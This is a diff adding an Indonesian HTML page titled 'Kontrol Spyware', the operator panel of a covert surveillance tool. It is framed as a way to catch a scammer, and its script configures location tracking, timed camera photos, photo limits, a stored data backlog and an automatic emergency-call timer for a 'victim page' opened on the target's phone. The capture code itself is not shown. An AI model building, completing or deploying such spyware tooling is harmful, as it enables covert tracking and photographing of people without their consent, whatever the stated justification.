@@ -1,0 +1,33 @@
+﻿<!DOCTYPE html><html lang="id"><head><meta charset="UTF-8"><title>Kontrol Spyware</title>
+<style>body{font-family:sans-serif;background:#101418;color:#eee;max-width:600px;margin:30px auto;padding:20px;border-radius:10px}
+.row{display:flex;justify-content:space-between;align-items:center;margin:14px 0;padding:10px;background:#1a2129;border-radius:6px}
+input{width:80px;background:#0c1014;color:#0f0;border:1px solid #333;padding:4px}
+button{background:#1f8b4c;color:#fff;border:0;padding:10px 20px;border-radius:6px;cursor:pointer}
+a{color:#6cf}</style></head><body>
+<h1>🕵️ Kontrol Spyware</h1>
+<p>Atur opsi sebelum halaman dibuka di HP penipu.</p>
+<div id="form">memuat…</div>
+<p><a href="/api/backlog">Backlog JSON</a> · <a href="/">Halaman korban</a></p>
+<script>
+const label={aktifLokasi:["Lacak lokasi","checkbox"],aktifKamera:["Ambil kamera","checkbox"],
+ intervalLokasi:["Interval lokasi (dtk)","num"],intervalFoto:["Interval foto (dtk)","num"],
+ kamera:["Kamera user/env","text"],autoPanicDetik:["Auto-112 (dtk, 0=off)","num"],
+ simpanBacklog:["Simpan backlog","checkbox"],maxFoto:["Maks foto","num"]};
+async function muat(){
+  const o=await (await fetch("/api/opsi")).json();
+  document.getElementById("form").innerHTML=Object.keys(label).map(k=>{
+    const[l,t]=label[k];
+    const inp=t==="checkbox"?`<input type="checkbox" id="${k}" ${o[k]?"checked":""}>`
+                            :`<input type="${t}" id="${k}" value="${o[k]}">`;
+    return `<div class="row"><span>${l}</span>${inp}</div>`;
+  }).join("")+`<br><button onclick="simpan()">💾 Simpan</button>`;
+}
+async function simpan(){
+  const o={};
+  for(const k in label){const el=document.getElementById(k);
+    o[k]=label[k][1]==="checkbox"?el.checked:label[k][1]==="num"?Number(el.value):el.value;}
+  await fetch("/api/opsi",{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify(o)});
+  alert("Tersimpan ✔");
+}
+muat();
+</script></body></html>
